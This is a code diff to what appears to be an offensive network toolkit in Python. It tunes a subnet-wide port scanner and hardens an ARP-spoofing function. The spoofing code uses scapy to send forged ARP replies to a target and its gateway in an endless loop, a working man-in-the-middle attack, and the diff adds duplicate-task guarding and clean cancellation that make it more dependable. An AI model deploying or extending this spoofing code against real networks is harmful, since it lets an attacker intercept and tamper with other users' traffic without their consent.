@@ -268,8 +268,21 @@ async def _scan_linux(params: Dict[str, Any]) -> Dict[str, Any]:
         if not targets:
             targets = [f"192.168.1.{i}" for i in range(1, 255)]
 
-    # NO semaphore, NO concurrency limit — full parallel scan
+    # Concurrency guard: cap simultaneous probes to avoid overwhelming the
+    # event loop / OS socket limits and prevent unnecessary task storms.
+    _MAX_CONCURRENT_PROBES = 64
+    _MAX_TARGETS = 512
+    semaphore = asyncio.Semaphore(_MAX_CONCURRENT_PROBES)
+
+    if len(targets) > _MAX_TARGETS:
+        targets = targets[:_MAX_TARGETS]
+
     async def _probe(ip: str, port: int) -> Dict[str, Any] | None:
+        """Probe a single ip:port with optional banner grab, guarded by semaphore."""
+        async with semaphore:
+            return await _probe_inner(ip, port)
+
+    async def _probe_inner(ip: str, port: int) -> Dict[str, Any] | None:
         """Probe a single ip:port with optional banner grab."""
         try:
             reader, writer = await asyncio.wait_for(
@@ -427,12 +440,27 @@ async def _arp_spoof_linux(params: Dict[str, Any]) -> Dict[str, Any]:
         pkt1 = Ether(dst=target_mac, src=attacker_mac) / ARP(op=2, pdst=target_ip, psrc=gateway_ip, hwdst=target_mac)
         pkt2 = Ether(dst=gateway_mac, src=attacker_mac) / ARP(op=2, pdst=gateway_ip, psrc=target_ip, hwdst=gateway_mac)
 
+        # Prevent duplicate spoof tasks for the same (target_ip, gateway_ip)
+        _spoof_key = (target_ip, gateway_ip)
+        _active_spoof_tasks = getattr(_arp_spoof_linux, "_active", {})
+
+        if _spoof_key in _active_spoof_tasks:
+            existing = _active_spoof_tasks[_spoof_key]
+            if not existing.done():
+                return {"success": True, "task_started": True, "target": target_ip,
+                        "gateway": gateway_ip, "note": "already running"}
+
         async def spoof():
-            while True:
-                sendp([pkt1, pkt2], iface=interface, verbose=0)
-                await asyncio.sleep(2)
+            try:
+                while True:
+                    sendp([pkt1, pkt2], iface=interface, verbose=0)
+                    await asyncio.sleep(2)
+            except asyncio.CancelledError:
+                pass
 
         task = asyncio.create_task(spoof())
+        _active_spoof_tasks[_spoof_key] = task
+        _arp_spoof_linux._active = _active_spoof_tasks
         return {"success": True, "task_started": True, "target": target_ip, "gateway": gateway_ip}
 
     except Exception as e:
